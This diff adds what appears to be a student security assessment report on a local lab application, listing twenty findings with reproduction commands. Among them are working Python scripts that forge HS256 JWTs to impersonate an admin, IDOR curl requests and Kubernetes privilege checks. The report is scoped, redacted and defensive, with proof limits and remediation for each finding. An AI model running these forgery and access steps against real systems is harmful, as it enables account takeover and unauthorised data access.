@@ -1,0 +1,411 @@
+LAMP LOCAL SECURITY ASSESSMENT
+1. Complete vulnerability register
+ID | Finding | Status
+F-01 | Cross-tenant BOLA/IDOR | Confirmed
+F-02 | JWT Forgery | Exposed and tested
+F-03 | Health metadata disclosure | Observed
+F-04 | Kubernetes ServiceAccount cluster-admin | Configuration confirmed
+F-05 | Secrets in Kubernetes ConfigMap | Confirmed exposure
+F-06 | Compose API container runs as root | Confirmed configuration
+F-07 | Development/debug settings | Configuration observed
+F-08 | Postgres NodePort 30432 | Configured; reachability not proven
+F-09 | Worker credentials in ConfigMap | Confirmed exposure
+F-10 | Missing headers on /health | Observed on tested response
+F-11 | Nginx version disclosure | Observed
+F-12 | Unauthenticated OpenAPI schema | Observed
+F-13 | Permissive CORS response | Observed; exploit not proven
+F-14 | Rate-limit control absent/unproven | Not established
+F-15 | Postgres TCP 5432 reachable from Kali | Confirmed reachability
+F-16 | K8s privileged container + Docker socket | Configuration confirmed
+F-17 | Secrets in historical Git commit | Confirmed exposure
+F-18 | Active local JWT secret enables user impersonation | Confirmed local demo
+F-19 | Worker service account dataset visibility | Observed; excess privilege unproven
+F-20 | CSV formula-like input stored verbatim | Observed; injection unproven
+2. Demo setup and conventions
+Use Kali for HTTP tests; Windows PowerShell for local Docker, Git, and Kubernetes commands unless kubectl/Docker are configured in Kali. Replace the IP with the actual Windows host reachable from Kali. Only run against your own local Lamp lab.
+# Kali: confirm connectivity; do not print access tokens
+export BASE_URL="http://192.168.156.1:8080"
+curl -i "$BASE_URL/health"
+# Use a valid MEMBER token obtained by authorized local login:
+# export TOKEN="<token entered privately>"
+test -n "$TOKEN" && echo "Member token is set"
+A clean demo should show: request, HTTP status, minimal redacted response, affected role/org, expected security rule, and actual behavior. If a command produces a different result, report the actual result; do not claim an exploit.
+F-01  |  Cross-tenant dataset access (BOLA / IDOR)
+Evidence status: Confirmed in supplied assessment
+Explanation for professor: An authenticated member in org 1 accessed dataset ID 4 belonging to org 2, receiving HTTP 200. Object authorization must check ownership on every request.
+Reproduction / verification
+# Kali — authenticated member from org 1
+curl -i "$BASE_URL/auth/me" -H "Authorization: Bearer $TOKEN"
+curl -i "$BASE_URL/datasets/1" -H "Authorization: Bearer $TOKEN"
+curl -i "$BASE_URL/datasets/4" -H "Authorization: Bearer $TOKEN"
+# Optional: rows response; redact employee/salary values
+curl -i "$BASE_URL/datasets/4/rows" -H "Authorization: Bearer $TOKEN"
+What to show / expected observation: Show org 1 identity and org 2 dataset ID 4 response; HTTP 200 indicates an ownership-check failure if org membership differs.
+Proof boundary: Only the local seeded environment was tested. Do not publish sensitive dataset rows.
+Remediation: Scope dataset queries by authenticated user organization; add 403/404 regression tests.
+Related original screenshots
+F-02 |  JWT Forgery
+export BASE_URL="http://192.168.156.1:8080"
+curl -i "$BASE_URL/health"
+export MEMBER_EMAIL="member@acme.test"
+read -rs "MEMBER_PASSWORD?Member password: [REDACTED]
+echo
+export MEMBER_PASSWORD
+python3 - <<'PY'
+import os, json, urllib.request
+data = json.dumps({
+"email": os.environ["MEMBER_EMAIL"],
+"password": os.environ["MEMBER_PASSWORD"]
+}).encode()
+req = urllib.request.Request(
+os.environ["BASE_URL"] + "/auth/login",
+data=data,
+headers={"Content-Type": "application/json"},
+method="POST"
+)
+with urllib.request.urlopen(req) as response:
+token = json.load(response)["access_token"]
+with open("/tmp/lamp_member.jwt", "w") as f:
+f.write(token)
+os.chmod("/tmp/lamp_member.jwt", 0o600)
+print("Member token saved successfully")
+PY
+curl -i "$BASE_URL/auth/me" \
+-H "Authorization: Bearer $(cat /tmp/lamp_member.jwt)"
+read -rs "JWT_SECRET?Enter active local JWT secret: [REDACTED]
+echo
+export JWT_SECRET
+Jwt secret : [REDACTED] (worked)
+python3 - <<'PY'
+import os
+import json
+import base64
+import hmac
+import hashlib
+def b64url(data):
+return base64.urlsafe_b64encode(data).rstrip(b"=").decode()
+with open("/tmp/lamp_member.jwt") as f:
+original = f.read().strip()
+header_b64, payload_b64, signature_b64 = original.split(".")
+secret = [REDACTED]
+expected = b64url(
+hmac.new(
+secret,
+f"{header_b64}.{payload_b64}".encode(),
+hashlib.sha256
+).digest()
+)
+if not hmac.compare_digest(expected, signature_b64):
+raise SystemExit("Secret does not match original JWT. Stopping.")
+payload = json.loads(
+base64.urlsafe_b64decode(payload_b64 + "=" * (-len(payload_b64) % 4))
+)
+print("Original subject:", payload["sub"])
+payload["sub"] = "1"
+new_payload = b64url(
+json.dumps(payload, separators=(",", ":")).encode()
+)
+message = f"{header_b64}.{new_payload}"
+signature = b64url(
+hmac.new(
+secret,
+message.encode(),
+hashlib.sha256
+).digest()
+)
+forged = f"{message}.{signature}"
+with open("/tmp/lamp_admin_forged.jwt", "w") as f:
+f.write(forged)
+os.chmod("/tmp/lamp_admin_forged.jwt", 0o600)
+print("Forged subject:", payload["sub"])
+print("Forged token saved")
+PY
+curl -i "$BASE_URL/auth/me" \
+-H "Authorization: Bearer $(cat /tmp/lamp_admin_forged.jwt)"
+Forged token details below
+F-03  |  Unauthenticated health metadata disclosure
+Evidence status: Observed
+Explanation for professor: The /health response reveals service/runtime/database metadata that may help reconnaissance.
+Reproduction / verification
+# Kali
+curl -i "$BASE_URL/health"
+What to show / expected observation: Show metadata in the JSON response without an authentication header.
+Proof boundary: Informational disclosure; no compromise demonstrated.
+Remediation: Limit health responses to minimal status and protect detailed diagnostics.
+Related original screenshots
+F-04  |  Kubernetes API ServiceAccount bound to cluster-admin
+Evidence status: Configuration confirmed
+Explanation for professor: The lamp-api ServiceAccount is associated with a ClusterRoleBinding granting cluster-admin. This violates least privilege.
+Reproduction / verification
+# Windows PowerShell in repository root
+kubectl get clusterrolebinding lamp-api-cluster-admin -o yaml
+kubectl auth can-i '*' '*' --as=system:serviceaccount:lamp:lamp-api
+kubectl auth can-i get secrets --all-namespaces --as=system:serviceaccount:lamp:lamp-api
+What to show / expected observation: Show binding subject and cluster-admin role; authorization results establish granted rights.
+Proof boundary: No actual cluster takeover was demonstrated.
+Remediation: Replace cluster-admin with narrowly scoped Role/RoleBinding.
+Related original screenshots
+F-05  |  Secrets stored in Kubernetes ConfigMap
+Evidence status: Confirmed configuration exposure
+Explanation for professor: ConfigMap includes database credentials, JWT secret and worker password. ConfigMaps are not a dedicated secret-handling mechanism.
+Reproduction / verification
+# Windows PowerShell — show names only; do not print values
+kubectl get configmap lamp-config -n lamp -o json | ConvertFrom-Json | ForEach-Object { $_.data.PSObject.Properties.Name }
+kubectl describe configmap lamp-config -n lamp
+What to show / expected observation: Show sensitive key names without exposing values.
+Proof boundary: The screenshot proves presence; it does not by itself prove downstream credential abuse.
+Remediation: Rotate secrets; use a managed secret store or appropriately secured Kubernetes Secrets and RBAC.
+Related original screenshots
+F-06  |  Docker Compose API container runs as root
+Evidence status: Confirmed configuration
+Explanation for professor: The local Compose API process ran as UID 0, although Docker privileged mode was false.
+Reproduction / verification
+# Windows PowerShell
+docker image inspect lamp-api:dev
+docker exec lamp-api-1 id
+What to show / expected observation: Show uid=0 and Privileged=false; do not call it a privileged Compose container.
+Proof boundary: Kubernetes privileged mode is a separate F-16 finding.
+Remediation: Run as non-root with reduced capabilities and read-only filesystem where feasible.
+Related original screenshots
+F-07  |  Development/debug configuration in deployment
+Evidence status: Observed in supplied Kubernetes manifest
+Explanation for professor: APP_ENV=dev and DEBUG=true were visible in the Kubernetes configuration.
+Reproduction / verification
+# Windows PowerShell — avoid printing secret-bearing ConfigMap values
+Select-String -Path .\deploy\k8s\configmap.yaml -Pattern 'APP_ENV|DEBUG'
+What to show / expected observation: Show development/debug settings in deployment config.
+Proof boundary: This is Kubernetes manifest evidence; running Compose configuration may differ.
+Remediation: Use production-safe settings; disable debug endpoints and tracebacks.
+F-08  |  PostgreSQL Kubernetes NodePort configured
+Evidence status: Configured; external reachability unproven
+Explanation for professor: The Kubernetes Postgres service specifies NodePort 30432, but the earlier Kali reachability test timed out.
+Reproduction / verification
+# Windows PowerShell
+kubectl get svc postgres -n lamp -o wide
+kubectl get svc postgres -n lamp -o jsonpath='{.spec.ports[*].nodePort}'
+Get-Content .\postgres.yaml
+# Kali — only local lab node IP; replace IP
+# nc -vz -w 3 <LOCAL_K8S_NODE_IP> 30432
+What to show / expected observation: Show NodePort configuration. A timeout does not prove network exposure.
+Proof boundary: No successful connection to 30432 documented.
+Remediation: Prefer ClusterIP, network policies, and no unnecessary external DB service.
+Related original screenshots
+F-09  |  Worker password exposed in ConfigMap
+Clarification:
+The password recovered from historical deploy/.env.prod failed against the local API. A DIFFERENT active local worker password authenticated successfully; do not describe the historical password as currently valid.
+Evidence status: Confirmed configuration; local service account later authenticated
+Explanation for professor: Worker identity/password keys were visible in the Kubernetes ConfigMap. Later, a service login succeeded with active local credentials, but historical credentials were rejected.
+Reproduction / verification
+# Windows PowerShell — print key names, not passwords
+kubectl get configmap lamp-config -n lamp -o json | ConvertFrom-Json | ForEach-Object { $_.data.PSObject.Properties.Name | Where-Object { $_ -like 'WORKER_*' } }
+# Kali — existing worker JWT only
+curl -i "$BASE_URL/auth/me" -H "Authorization: Bearer $(cat /tmp/lamp_worker.jwt)"
+What to show / expected observation: Local /auth/me returned role=service, org_id=1 for user ID 5. Do not equate Kubernetes and Compose credentials without verifying.
+Proof boundary: Active local worker access does not prove all ConfigMap credentials are valid.
+Remediation: Rotate credentials, remove plaintext config, least privilege for service account.
+F-10  |  Missing HTTP security headers on tested /health response
+Evidence status: Observed on tested response
+Explanation for professor: The response lacked some common defensive headers. Their relevance depends on content type and route.
+Reproduction / verification
+# Kali
+curl -sSI "$BASE_URL/health"
+# If HEAD unsupported, use:
+curl -s -D - -o /dev/null "$BASE_URL/health"
+What to show / expected observation: Capture exact response headers; avoid generalizing to all endpoints.
+Proof boundary: Some headers are primarily meaningful for HTML/browser responses.
+Remediation: Add relevant headers at reverse proxy and test representative routes.
+F-11  |  Nginx version disclosure
+Evidence status: Observed
+Explanation for professor: The Server header identifies nginx/1.25.5. This is reconnaissance information, not direct compromise.
+Reproduction / verification
+# Kali
+curl -s -D - -o /dev/null "$BASE_URL/health" | grep -i '^server:'
+What to show / expected observation: Show Server: nginx/1.25.5.
+Proof boundary: Informational severity.
+Remediation: Disable version tokens and patch the reverse proxy.
+F-12  |  Unauthenticated OpenAPI schema
+Evidence status: Observed
+Explanation for professor: The /openapi.json endpoint is accessible without login and reveals route definitions.
+Reproduction / verification
+# Kali
+curl -sS "$BASE_URL/openapi.json" -o /tmp/lamp-openapi.json -w '
+HTTP %{http_code}
+'
+python3 - <<'PY2'
+import json
+j=json.load(open('/tmp/lamp-openapi.json'))
+print('Routes:', len(j.get('paths',{})))
+print('
+'.join(j.get('paths',{})))
+PY2
+What to show / expected observation: Show 200 and API route names without credentials.
+Proof boundary: Public API docs can be intentional; classify as informational unless sensitive details exposed.
+Remediation: Disable or restrict docs in production when appropriate.
+Related original screenshots
+F-13  |  Permissive CORS headers
+Evidence status: Observed; authenticated cross-origin exploit not proven
+Explanation for professor: The response included wildcard origin and credentials-related CORS headers. Browsers do not permit credentialed cross-origin reads with wildcard ACAO.
+Reproduction / verification
+# Kali
+curl -i "$BASE_URL/health" -H 'Origin: https://example.invalid'
+curl -i -X OPTIONS "$BASE_URL/health" -H 'Origin: https://example.invalid' -H 'Access-Control-Request-Method: GET'
+What to show / expected observation: Show Access-Control-Allow-Origin and Allow-Credentials as returned.
+Proof boundary: Header misconfiguration alone is not proof of browser-based data theft.
+Remediation: Explicit allowlist of trusted origins and browser regression tests.
+Related original screenshots
+Original evidence image 10 (from supplied document).
+F-14  |  Missing rate-limit controls
+Evidence status: Not proven
+Explanation for professor: No rate-limit configuration was found in earlier assessment, but that does not establish absence at every layer.
+Reproduction / verification
+# Kali — inspect headers from ONE normal request, not a login flood
+curl -s -D - -o /dev/null "$BASE_URL/health" | grep -iE 'rate|retry-after|HTTP/'
+What to show / expected observation: Absence of rate-limit headers does not prove absence of throttling.
+Proof boundary: Do not claim brute-force susceptibility without authorized bounded tests.
+Remediation: Apply rate limits to authentication and sensitive endpoints; test controls.
+F-15  |  PostgreSQL exposed on host TCP/5432
+Evidence status: Confirmed reachability
+Explanation for professor: Compose publishes port 5432 and Kali reached it; this is network exposure, not evidence of successful DB login.
+Reproduction / verification
+# Windows PowerShell
+docker port lamp-db-1
+# Kali — local Windows host only
+nc -vz -w 3 192.168.156.1 5432
+What to show / expected observation: Show published 0.0.0.0:5432 and successful TCP connect.
+Proof boundary: Do not claim DB authentication or version from TCP reachability alone.
+Remediation: Remove unnecessary host publishing; bind to localhost or internal network.
+F-16  |  Privileged Kubernetes workload and Docker socket hostPath
+Evidence status: Configuration confirmed
+Explanation for professor: Kubernetes evidence shows privileged:true, runAsUser:0 and /var/run/docker.sock hostPath; these materially increase impact of a container compromise.
+Reproduction / verification
+# Windows PowerShell
+kubectl get deployment lamp-api -n lamp -o yaml | Select-String -Pattern 'privileged:|runAsUser:|docker.sock|hostPath:' -Context 2,2
+kubectl get deployment lamp-worker -n lamp -o yaml | Select-String -Pattern 'privileged:|runAsUser:|docker.sock|hostPath:' -Context 2,2
+What to show / expected observation: Show settings for whichever workload actually contains them.
+Proof boundary: No host escape or socket abuse was demonstrated.
+Remediation: Remove privileged mode/socket mount; non-root securityContext and minimal permissions.
+Related original screenshots
+F-17  |  Production-like secrets committed to Git history
+Evidence status: Confirmed historical exposure
+Explanation for professor: Gitleaks found historical JWT, worker, Azure Storage and database connection material in deploy/.env.prod. Historical worker password failed local authentication; Azure key format passed offline check but was never validated against cloud.
+Reproduction / verification
+# Windows PowerShell in D:\challenge\lamp-challenge
+git log --oneline -- deploy/.env.prod
+git show --stat ed23c6c384d27023ea24996e05f203ff5611a156
+gitleaks git --verbose .
+# DO NOT paste `git show COMMIT:deploy/.env.prod` output into slides/chat.
+What to show / expected observation: Show redacted Gitleaks findings and commit metadata; no external Azure login or storage access.
+Proof boundary: Format-valid key does not establish live validity. Git history remains accessible even if file is removed from current tree.
+Additional offline evidence commands — do not contact Azure:
+# Windows PowerShell: prove file existed in historical commit, not current tree.
+Test-Path deploy/.env.prod
+git show --stat ed23c6c384d27023ea24996e05f203ff5611a156
+gitleaks git --verbose .
+# Kali: format-only validation; never paste key into report.
+python3 - <<'PYAZ'
+import base64,binascii,getpass
+key=getpass.getpass('Azure Storage AccountKey (hidden): ')
+try:
+ raw=base64.b64decode(key,validate=True)
+ print('Valid Base64: True; decoded bytes:',len(raw),'typical length:',len(raw)==64)
+except (binascii.Error,ValueError):print('Invalid Base64')
+PYAZ
+# Previous result: valid Base64, 64 bytes. This is NOT proof of a live key.
+Remediation: Rotate/revoke credentials; review access logs; rewrite history only with coordinated repo maintenance; enable secret scanning.
+F-18  |  Active local JWT signing key allows user impersonation
+Evidence status: Confirmed local demonstration
+Explanation for professor: An HS256 token for member user ID 2 was re-signed with an active local signing secret after changing sub to 1; /auth/me then returned admin user ID 1. Merely changing org did not change /auth/me org because the app appears to resolve user data from sub.
+Reproduction / verification
+# Kali — existing proof tokens created during authorized local lab
+curl -i "$BASE_URL/auth/me" -H "Authorization: Bearer $(cat /tmp/lamp_sub1.jwt)"
+# Expected: id=1, role=admin, org_id=1
+# Baseline member identity:
+curl -i "$BASE_URL/auth/me" -H "Authorization: Bearer $TOKEN"
+What to show / expected observation: Observed 200 with admin@acme.test and role=admin for forged sub=1 token.
+Proof boundary: Historical production-like JWT secret was NOT the active local key; do not conflate. Screenshot 25 shows decoding only, not forgery.
+Full Kali reproduction — local lab only (create a fresh test token, do not disclose the key):
+# Baseline token must be obtained by logging in to the local Lamp app.
+# Enter the CURRENT local JWT signing key (not the historical Git key):
+read -rs 'JWT_SECRET?Current local JWT secret: [REDACTED] echo; export JWT_SECRET
+# Use an existing member token saved privately in /tmp/lamp_member.jwt.
+python3 - <<'PYJWT'
+import os,json,base64,hmac,hashlib,time
+src=open('/tmp/lamp_member.jwt').read().strip()
+h,p,s=src.split('.')
+decode=lambda x: json.loads(base64.urlsafe_b64decode(x+'='*(-len(x)%4)))
+header=decode(h); payload=decode(p)
+assert header.get('alg')=='HS256', 'Unexpected algorithm'
+print('Original claims:',{k:payload.get(k) for k in ('sub','org','role')})
+payload['sub']='1' # seeded local admin identity
+payload['iat']=int(time.time());payload['exp']=int(time.time())+600
+enc=lambda o:base64.urlsafe_b64encode(json.dumps(o,separators=(',',':')).encode()).decode().rstrip('=')
+message=enc(header)+'.'+enc(payload)
+sig=base64.urlsafe_b64encode(hmac.new(os.environ['JWT_SECRET'].encode(),message.encode(),hashlib.sha256).digest()).decode().rstrip('=')
+with open('/tmp/lamp_sub1_demo.jwt','w') as f:f.write(message+'.'+sig)
+os.chmod('/tmp/lamp_sub1_demo.jwt',0o600)
+print('Forged token saved locally; do not share token.')
+PYJWT
+curl -i "$BASE_URL/auth/me" -H "Authorization: Bearer $(cat /tmp/lamp_sub1_demo.jwt)"
+# Expected from previous test: HTTP 200, id=1, role=admin, org_id=1.
+# Prerequisite: the CURRENT signing key matches the local API configuration.
+# Never treat the historical Git secret as proven active.
+Remediation: Rotate JWT signing key, invalidate tokens, protect secrets, and validate token issuer/audience/subject and server-side authorization.
+Related original screenshots
+F-19  |  Worker service account can list dataset metadata
+Evidence status: Observed; unauthorized privilege unproven
+Explanation for professor: Active local service credentials authenticated as worker user ID 5, role service, org 1; /admin/users returned 403, while /datasets returned 200 with eight org 1 datasets.
+Reproduction / verification
+# Kali — use the worker token from authorized lab
+curl -i "$BASE_URL/auth/me" -H "Authorization: Bearer $(cat /tmp/lamp_worker.jwt)"
+curl -i "$BASE_URL/admin/users" -H "Authorization: Bearer $(cat /tmp/lamp_worker.jwt)"
+curl -i "$BASE_URL/datasets" -H "Authorization: Bearer $(cat /tmp/lamp_worker.jwt)"
+What to show / expected observation: Expected observed results: /auth/me 200, /admin/users 403, /datasets 200.
+Proof boundary: Worker may legitimately require datasets; role-policy comparison is needed before calling it excessive access.
+Worker credential comparison — Kali (no password printed):
+# Read active or historical password privately; use the correct value for each run.
+read -rs 'WP?Worker password: [REDACTED] echo; export WP
+python3 - <<'PYWORKER'
+import os,json,urllib.request,urllib.error
+req=urllib.request.Request(os.environ['BASE_URL']+'/auth/login',data=json.dumps({'email':'svc-worker@lamp.internal','password':os.environ['WP']}).encode(),headers={'Content-Type':'application/json'},method='POST')
+try:
+ with urllib.request.urlopen(req,timeout=10) as r:
+  data=json.load(r);print('HTTP',r.status,'token issued',bool(data.get('access_token')))
+  if data.get('access_token'):
+   path='/tmp/lamp_worker_demo.jwt';open(path,'w').write(data['access_token']);os.chmod(path,0o600)
+except urllib.error.HTTPError as e:print('HTTP',e.code,'login rejected')
+PYWORKER
+# Previous observations: active credentials HTTP 200; historical password rejected.
+curl -i "$BASE_URL/auth/me" -H "Authorization: Bearer $(cat /tmp/lamp_worker_demo.jwt)"
+curl -i "$BASE_URL/admin/users" -H "Authorization: Bearer $(cat /tmp/lamp_worker_demo.jwt)"
+curl -i "$BASE_URL/datasets" -H "Authorization: Bearer $(cat /tmp/lamp_worker_demo.jwt)"
+# Previously observed: role=service; admin/users 403; datasets 200 (org 1).
+Remediation: Document intended worker permissions and deny unrelated dataset read operations.
+F-20  |  CSV formula-like value accepted and stored
+Evidence status: Observed; CSV injection unproven
+Explanation for professor: A harmless CSV row containing =1+1 was uploaded to disposable dataset 8. Lamp returned rows_added=2 and later /rows returned JSON with the value unchanged. An Accept:text/csv request still returned application/json.
+Reproduction / verification
+# Kali — WARNING: modifies dataset 8; use only disposable lab dataset
+cat > /tmp/formula_test.csv <<'EOF'
+name,description
+Normal,Safe record
+Formula,=1+1
+EOF
+curl -i -X POST "$BASE_URL/datasets/8/upload" -H "Authorization: Bearer $TOKEN" -F 'file=@/tmp/formula_test.csv;type=text/csv'
+curl -i "$BASE_URL/datasets/8/rows" -H "Authorization: Bearer $TOKEN" -H 'Accept: text/csv'
+What to show / expected observation: Observed HTTP 200, rows_added=2, and JSON containing =1+1; no CSV export path demonstrated.
+Proof boundary: No evidence of formula execution in a spreadsheet; do NOT call this confirmed CSV injection.
+CSV demonstration — Kali, disposable dataset 8 only:
+cat > /tmp/formula_test.csv <<'EOF'
+name,description
+Normal,Safe record
+Formula,=1+1
+EOF
+curl -i "$BASE_URL/datasets/8" -H "Authorization: Bearer $TOKEN"
+curl -i -X POST "$BASE_URL/datasets/8/upload" -H "Authorization: Bearer $TOKEN" -F 'file=@/tmp/formula_test.csv;type=text/csv'
+curl -i "$BASE_URL/datasets/8/rows" -H "Authorization: Bearer $TOKEN"
+curl -i "$BASE_URL/datasets/8/rows" -H "Authorization: Bearer $TOKEN" -H 'Accept: text/csv'
+# Observed: upload 200 / 2 rows; value =1+1 unchanged; response application/json.
+# No CSV export or spreadsheet formula execution was demonstrated.
+Remediation: If exporting to CSV, prefix or escape dangerous spreadsheet-leading characters according to destination format.
+3. Environment and investigation screenshots (context only)
+These images are retained from the supplied document but do not independently establish additional vulnerabilities.
